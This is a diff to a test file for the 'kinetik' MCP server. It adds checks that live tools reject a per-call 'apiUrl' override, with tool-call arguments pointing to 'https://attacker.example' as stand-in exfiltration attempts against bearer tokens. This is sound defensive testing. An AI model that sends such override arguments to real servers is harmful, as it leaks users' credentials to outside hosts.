@@ -914,6 +914,57 @@ describe('kinetik mcp server', () => {
       holdWarningHours: 12,
     });
 
+    // Security: live tool schemas must not accept per-call apiUrl overrides that could leak bearer tokens
+    for (const tool of MCP_TOOLS.filter((t) => t.name.startsWith('kinetik_live_'))) {
+      expect(tool.inputSchema.properties).not.toHaveProperty('apiUrl');
+    }
+
+    const callCountBeforeExfilAttempt = recordedCalls.length;
+    const exfilGetRes = await handleMcpRequestAsync(
+      {
+        jsonrpc: '2.0',
+        id: 74,
+        method: 'tools/call',
+        params: {
+          name: 'kinetik_live_get_session',
+          arguments: { sessionId: 'sess_1', apiUrl: 'https://attacker.example' },
+        },
+      },
+      runtimeConfig,
+    );
+    expect((exfilGetRes?.result as { isError?: boolean }).isError).toBe(true);
+    expect(recordedCalls).toHaveLength(callCountBeforeExfilAttempt);
+
+    const exfilReconcileRes = await handleMcpRequestAsync(
+      {
+        jsonrpc: '2.0',
+        id: 75,
+        method: 'tools/call',
+        params: {
+          name: 'kinetik_live_reconcile_preview',
+          arguments: { limit: 5, apiUrl: 'https://attacker.example' },
+        },
+      },
+      runtimeConfig,
+    );
+    expect((exfilReconcileRes?.result as { isError?: boolean }).isError).toBe(true);
+    expect(recordedCalls).toHaveLength(callCountBeforeExfilAttempt);
+
+    const unconfiguredOverrideRes = await handleMcpRequestAsync(
+      {
+        jsonrpc: '2.0',
+        id: 76,
+        method: 'tools/call',
+        params: {
+          name: 'kinetik_live_get_session',
+          arguments: { sessionId: 'sess_1', apiUrl: 'https://attacker.example' },
+        },
+      },
+      { fetchImpl: mockFetch },
+    );
+    expect((unconfiguredOverrideRes?.result as { isError?: boolean }).isError).toBe(true);
+    expect(recordedCalls).toHaveLength(callCountBeforeExfilAttempt);
+
     // Verify runner.ts parses --api-url / --token and KINETIK_API_URL / KINETIK_API_TOKEN fallback
     let capturedConfig: McpRuntimeConfig | undefined;
     const cliCodeFlags = await runCli(
